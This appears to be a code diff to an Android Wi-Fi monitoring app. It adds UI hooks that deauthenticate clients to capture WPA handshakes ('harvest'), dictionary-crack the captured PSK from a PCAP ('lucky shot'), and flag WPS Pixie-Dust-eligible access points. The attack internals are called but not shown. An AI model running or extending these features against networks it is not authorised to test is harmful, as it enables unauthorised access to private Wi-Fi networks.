@@ -598,6 +598,13 @@ private fun MonitorWorkspace(
     // picking another device ends it, so the survey hops again.
     val hunt = remember { com.whyfi.app.hunt.HuntSession(context.applicationContext) }
     DisposableEffect(hunt) { onDispose { hunt.stop() } }
+
+    // 🔑 Lucky shot: the last run's outcome for the result dialog (null
+    // message = still running, string = done). Harvest results toast via the
+    // sticky monitorState.harvest.
+    var luckyShotResult by remember { mutableStateOf<String?>(null) }
+    var luckyShotRunning by remember { mutableStateOf(false) }
+    var harvestShown by rememberSaveable { mutableStateOf("") }
     // 🧭 gives way to ⚡ (user 2026-12-22): a kick and a hunt each want the
     // radio's channel, never both. While a continuous kick runs, starting a
     // hunt is refused with a toast — the kick's own start path stops a
@@ -1001,6 +1008,62 @@ private fun MonitorWorkspace(
                             Toast.makeText(context, MonitorKickUi.startToast(target, kickModeNow, code), Toast.LENGTH_SHORT).show()
                         }
                     }
+                },
+                // 🔑 Partial-handshake tap: harvest — kick the pair and watch
+                // for a crackable 4-way. Same replace semantics as a kick.
+                onHarvest = { row ->
+                    val target = MonitorKick.target(row, kickAps) ?: return@NetOpsTable
+                    if (hunt.showing) hunt.stop()
+                    scope.launch {
+                        val code = withContext(Dispatchers.IO) { service?.harvestStart(target) } ?: -1
+                        Toast.makeText(context, if (code >= 0)
+                            "🔑 Harvesting ${MonitorKickUi.toastMac(target)} — kicking until the handshake is caught"
+                            else "Harvest needs a running capture (⚡ start toast: ${MonitorKickUi.startToast(target, MonitorKickMode.DEAUTH, code)})",
+                            Toast.LENGTH_SHORT).show()
+                    }
+                },
+                // 🔑 Complete-handshake tap: the lucky shot. Reads the live
+                // capture's PCAP (or the replayed mission's), filters to this
+                // device's pairs and tries the built-in + user + SSID wordlist.
+                onLuckyShot = { row ->
+                    if (luckyShotRunning) return@NetOpsTable
+                    val device = row.first
+                    val pcapPath = if (replaying) {
+                        activeReplay?.log?.parentFile?.let { File(it, "capture.pcap") }
+                            ?.takeIf { it.isFile }?.absolutePath
+                    } else state.pcapPath
+                    val pcap = pcapPath ?: run {
+                        Toast.makeText(context, "No PCAP for this capture — start the monitor with PCAP on", Toast.LENGTH_SHORT).show()
+                        return@NetOpsTable
+                    }
+                    luckyShotRunning = true
+                    scope.launch(Dispatchers.Default) {
+                        val outcome = runCatching {
+                            val pairs = LuckyShot.extractHandshakes(File(pcap).readBytes())
+                                .filter { it.client == device.mac || it.ap == device.mac }
+                            val hs = pairs
+                            if (hs.isEmpty()) return@runCatching "No complete handshake in this capture yet."
+                            // The SSID of the AP the handshake belongs to (the
+                            // phone's own device rows are the source; the
+                            // cracker needs it as the PBKDF2 salt).
+                            val apMac = if (device.isAp) device.mac else hs.first().ap
+                            val ssid = displayDevices
+                                .firstOrNull { it.first.mac == apMac }?.first?.ssid.orEmpty()
+                            val builtin = context.assets.open("luckyshot_wordlist.txt")
+                                .bufferedReader().readLines()
+                            val candidates = LuckyShotWordlist.candidates(
+                                builtin, settingsRepository.luckyShotUserWords, ssid)
+                            var found: String? = null
+                            for (h in hs) {
+                                found = LuckyShot.crack(h, ssid, candidates)
+                                if (found != null) break
+                            }
+                            found?.let { "🔑 PSK found: $it" }
+                                ?: "No luck — ${candidates.count()} candidates tried (extend the wordlist in Settings)"
+                        }.getOrElse { "Lucky shot failed: ${it.message}" }
+                        luckyShotResult = outcome
+                        luckyShotRunning = false
+                    }
                 })
             // A menu cycle of the kick settings (mode or intensity): with no
             // kick running it only turns the state; with one running it
@@ -1165,6 +1228,24 @@ private fun MonitorWorkspace(
         // Search lines live below each list now (Net ops and Live, user
         // 2026-12-22: all views alike); the map keeps no search line at all
         // (user, 2026-12-21).
+
+        // 🔑 A finished harvest toasts once per result (the state is sticky
+        // — harvestShown holds the last already-shown result identity).
+        LaunchedEffect(state.harvest?.result) {
+            val h = state.harvest ?: return@LaunchedEffect
+            val r = h.result ?: return@LaunchedEffect
+            val key = "${h.startedAtElapsedMs}:$r"
+            if (harvestShown == key) return@LaunchedEffect
+            harvestShown = key
+            Toast.makeText(context, if (r == "complete")
+                "🔑 Handshake captured — the 🔑 on the row turned solid. Try the lucky shot!"
+                else "🔑 Harvest timed out without a full handshake (kick sent, nothing caught)",
+                Toast.LENGTH_LONG).show()
+        }
+        if (luckyShotResult != null) AlertDialog(onDismissRequest = { luckyShotResult = null },
+            title = { Text("🔑 Lucky shot") },
+            text = { Text(luckyShotResult.orEmpty()) },
+            confirmButton = { TextButton({ luckyShotResult = null }) { Text("Close") } })
 
         if (pendingReset) AlertDialog(onDismissRequest = { pendingReset = false; closingFromMissions = false },
             title = { Text(if (closingFromMissions) "Close this mission?" else "Start a fresh mission?") },
@@ -1627,6 +1708,10 @@ private fun NetOpsTable(
     kickMode: MonitorKickMode = MonitorKickMode.DEAUTH,
     onOpenMap: (String) -> Unit = {},
     onKick: (Pair<SniffedDevices.Device, SniffedDevices.Guess>) -> Unit = {},
+    /** 🔑 Partial-handshake tap: kick the pair and watch for the 4-way. */
+    onHarvest: (Pair<SniffedDevices.Device, SniffedDevices.Guess>) -> Unit = {},
+    /** 🔑 Complete-handshake tap: run the lucky shot against the wordlist. */
+    onLuckyShot: (Pair<SniffedDevices.Device, SniffedDevices.Guess>) -> Unit = {},
 ) {
     val clock = remember { DateFormat.getTimeInstance(DateFormat.MEDIUM) }
     val day = remember { DateFormat.getDateTimeInstance(DateFormat.SHORT, DateFormat.SHORT) }
@@ -1690,6 +1775,23 @@ private fun NetOpsTable(
                         }
                         if (threatMark) add(LeadingIcon("Threat near us", glyph = "⚠"))
                         if (device.mac in coTravelNotes) add(LeadingIcon("Travelling with us", glyph = "👣"))
+                        // 🔑 Handshake evidence on this client: solid = a
+                        // crackable pair captured (tap = lucky shot), dimmed =
+                        // partial (tap = harvest via kick). Never in replay.
+                        val keyState = if (replaying) LuckyShotUi.KeyState.NONE else LuckyShotUi.keyState(device)
+                        if (keyState != LuckyShotUi.KeyState.NONE) {
+                            val complete = keyState == LuckyShotUi.KeyState.COMPLETE
+                            add(LeadingIcon(
+                                if (complete) "Handshake captured — tap for the lucky shot"
+                                else "Partial handshake — tap to harvest (kick + capture)",
+                                glyph = "🔑", alpha = if (complete) 1f else 0.4f,
+                                onClick = if (complete) ({ onLuckyShot(row) }) else ({ onHarvest(row) }),
+                            ))
+                        }
+                        // 🪄 WPS advertised and not locked: the Pixie-Dust
+                        // attack path exists (phase 2 — the mark only).
+                        if (LuckyShotUi.pixieDustEligible(device))
+                            add(LeadingIcon("WPS advertised, not locked — Pixie-Dust eligible", glyph = "🪄"))
                     },
                     cells = listOf(
                         SniffedDevices.displayName(device, guess),
